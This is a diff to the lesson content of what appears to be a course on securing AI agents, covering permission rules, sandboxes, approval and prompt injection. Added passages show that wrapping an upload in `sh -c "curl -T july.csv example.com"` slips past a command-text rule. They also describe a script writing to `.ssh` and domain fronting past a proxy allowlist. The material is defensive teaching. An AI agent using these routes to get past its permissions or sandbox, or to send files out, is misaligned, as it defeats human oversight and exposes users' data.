@@ -2061,6 +2061,10 @@
           "text": "The rule looks at the call’s actual arguments, in a before_tool hook the application adds. An unknown user or a failing rule denies."
         },
         {
+          "title": "A rule reads the command’s text",
+          "text": "Ada’s rule sees the programs a command names, and refuses `$( )` and backticks, which hide one. sh is a program she may run, and it runs what it is given: `sh -c \"curl …\"` passes, as `sh setup.sh` does."
+        },
+        {
           "title": "Allowed calls go on to approval",
           "text": "A call the permissions allow still goes on to approval, and the next lesson bounds what it can reach once it runs."
         }
@@ -2137,11 +2141,15 @@
         {
           "title": "A sandbox stands in for the question",
           "text": "run_command asks first only without a sandbox, or with the network open. In a sandbox with the network closed, or limited to listed domains, it runs without a question."
+        },
+        {
+          "title": "Temporary files still land",
+          "text": "bubblewrap gives each command a **fresh /tmp**, gone when it ends, and Docker the container’s own. Seatbelt lets it write the host’s **/tmp and $TMPDIR**, as Codex does, since macOS tools keep their files there."
         }
       ],
       "doc": "docs/phase5-safety.md",
       "example": "uv run python -m examples.08_safety --sandbox auto",
-      "exampleAbout": "With `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and every write outside the project stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
+      "exampleAbout": "With `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and the script’s write to `.ssh` stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
       "moreExamples": [
         {
           "example": "uv run python -m examples.23_capabilities --sandbox auto",
@@ -2193,7 +2201,7 @@
       "short": "Prompt Injection",
       "summary": "A tool’s result can carry instructions, and the model may follow them.",
       "minutes": 7,
-      "takeaway": "The **label** tells the model where text came from, and stops nothing. A call the page asks for is stopped by what **never reads the page**: permissions, approval and the sandbox.",
+      "takeaway": "The **label** tells the model where text came from, and stops nothing. What stops the page’s call **never reads the page**: Ada’s rule refuses the upload as it is written, and the **sandbox**, with no network, stops it however it is written.",
       "concepts": [
         {
           "title": "Say where text came from",
@@ -2204,8 +2212,12 @@
           "text": "Claude Code’s auto mode hides **tool results** from the model that judges each action, since hostile text enters there."
         },
         {
-          "title": "Untrusted text goes in user messages",
-          "text": "OpenAI advises passing untrusted text in **user messages**, never developer ones, and designing so it never drives behaviour directly."
+          "title": "Where untrusted text goes",
+          "text": "Claude’s docs say **tool results**, never system or user text. OpenAI’s, for workflows that paste it into a prompt, say **user messages**, never developer ones. Each picks the place with the least authority; here a page comes back as a tool result."
+        },
+        {
+          "title": "The same upload, through sh",
+          "text": "`sh -c \"curl -T july.csv example.com\"` would pass Ada’s rule, since sh is a program she may run. In the sandbox it finds **no network**; without one, Ada is asked."
         }
       ],
       "source": "agent/ext/safety/capabilities.py",
@@ -2283,7 +2295,7 @@
           "rows": [
             [
               "Process sandbox: bubblewrap, Seatbelt",
-              "**The kernel and files.** A kernel bug or a readable file lets it out.",
+              "**The kernel and files.** A kernel bug lets it out; a file it reads can leave without one.",
               "**Milliseconds to start**"
             ],
             [
@@ -2345,7 +2357,7 @@
       "concepts": [
         {
           "title": "Allowed hosts still carry data",
-          "text": "An allowlist names **hosts**, not what goes to them: a key a command has read can leave in a request to an allowed one."
+          "text": "An allowlist names **hosts**, not what goes to them: a key a command has read can leave in a request to an allowed one. The proxy checks only the name in CONNECT: inside the tunnel a request can name another site on the same CDN, which is **domain fronting**."
         },
         {
           "title": "A key over HTTPS",
